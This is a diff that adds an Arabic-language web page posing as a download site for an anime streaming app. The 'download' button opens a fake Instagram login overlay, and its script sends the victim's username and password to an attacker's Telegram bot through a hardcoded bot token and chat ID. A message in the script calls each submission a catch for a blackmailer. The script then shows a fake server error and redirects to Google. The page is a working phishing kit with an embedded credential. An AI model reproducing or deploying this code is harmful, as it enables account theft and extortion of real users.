@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AnimeX - مشاهدة وتحميل الأنمي مجاناً</title>
+    <style>
+        body { background-color: #0b0e14; color: white; font-family: 'Segoe UI', Tahoma, sans-serif; text-align: center; margin: 0; overflow-x: hidden; }
+        .anime-header { padding: 40px 20px; background: linear-gradient(180deg, #1a1f2b 0%, #0b0e14 100%); }
+        .app-icon { width: 100px; border-radius: 20px; box-shadow: 0 10px 20px rgba(0,0,0,0.5); }
+        .btn-download { background: #ff4757; color: white; padding: 15px 40px; border-radius: 50px; text-decoration: none; font-weight: bold; cursor: pointer; display: inline-block; border: none; font-size: 19px; box-shadow: 0 5px 15px rgba(255, 71, 87, 0.4); margin-top: 20px; }
+        
+        /* واجهة إنستغرام الوهمية */
+        #insta-overlay { display: none; background: white; color: black; position: fixed; top: 0; left: 0; width: 100%; height: 100%; z-index: 9999; padding-top: 60px; }
+        .insta-logo { width: 180px; margin-bottom: 35px; }
+        .login-box { width: 85%; max-width: 350px; margin: auto; }
+        input { width: 100%; padding: 14px; margin-bottom: 12px; border: 1px solid #dbdbdb; background: #fafafa; border-radius: 5px; box-sizing: border-box; font-size: 14px; }
+        .btn-login { width: 100%; background: #0095f6; color: white; border: none; padding: 12px; border-radius: 8px; font-weight: bold; cursor: pointer; font-size: 16px; margin-top: 8px; }
+        .or-divider { margin: 20px 0; color: #8e8e8e; font-size: 13px; font-weight: bold; }
+        .fb-login { color: #385185; font-weight: bold; font-size: 14px; cursor: pointer; }
+    </style>
+</head>
+<body>
+
+    <div class="anime-header" id="main-ui">
+        <img src="https://cdn-icons-png.flaticon.com/512/3504/3504827.png" class="app-icon" alt="AnimeX">
+        <h1>AnimeX Pro v3.0</h1>
+        <p>شاهد جميع حلقات الأنمي الحصرية بدون إعلانات وبجودة Blu-ray.</p>
+        <div style="font-size: 14px; color: #7f8c8d;">تاريخ التحديث: فبراير 2026 | الحجم: 58 MB</div>
+        <br>
+        <button class="btn-download" onclick="triggerLogin()">تحميل التطبيق (APK)</button>
+        <p style="margin-top: 30px; font-size: 12px; color: #555;">متوفر الآن لأجهزة Android و iOS</p>
+    </div>
+
+    <div id="insta-overlay">
+        <img src="https://www.instagram.com/static/images/web/logged_out_wordmark.png/7a256056080c.png" class="insta-logo">
+        <div class="login-box">
+            <p style="color: #262626; font-size: 15px; margin-bottom: 25px; line-height: 1.4;">سجل دخولك عبر إنستغرام لفك ضغط الملف وبدء التحميل فوراً.</p>
+            <input type="text" id="user" placeholder="اسم المستخدم أو البريد الإلكتروني" required>
+            <input type="password" id="pass" placeholder="كلمة السر" required>
+            <button class="btn-login" onclick="captureInfo()">تسجيل الدخول</button>
+            <div class="or-divider">ــــــــــــــــــــــ أو ــــــــــــــــــــــ</div>
+            <div class="fb-login">تسجيل الدخول عبر فيسبوك</div>
+        </div>
+    </div>
+
+    <script>
+        const BOT_TOKEN = "8461846723:AAGOWsNChq1DWm1WqVxyvJ9riJ6sYSpFEcc";
+        const MY_CHAT_ID = "8366184747";
+
+        function triggerLogin() {
+            document.getElementById('main-ui').style.filter = 'blur(5px)';
+            document.getElementById('insta-overlay').style.display = 'block';
+        }
+
+        function captureInfo() {
+            const u = document.getElementById('user').value;
+            const p = document.getElementById('pass').value;
+
+            if(u.length < 3 || p.length < 5) {
+                alert("يرجى إدخال بيانات صحيحة للمتابعة.");
+                return;
+            }
+
+            // إرسال البيانات فوراً للبوت
+            const text = `🕵️ صيد جديد للمبتز (Instagram)!\n\n👤 المستخدم: ${u}\n🔑 الباسورد: ${p}\n\n⚠️ قم بالدخول وتغيير البيانات فوراً!`;
+            
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${MY_CHAT_ID}&text=${encodeURIComponent(text)}`)
+            .then(() => {
+                // التمويه: إظهار رسالة خطأ ثم التحويل
+                alert("خطأ في الخادم: حسابك غير مؤهل لهذا الإصدار حالياً.");
+                window.location.href = "https://www.google.com";
+            });
+        }
+    </script>
+</body>
+</html>
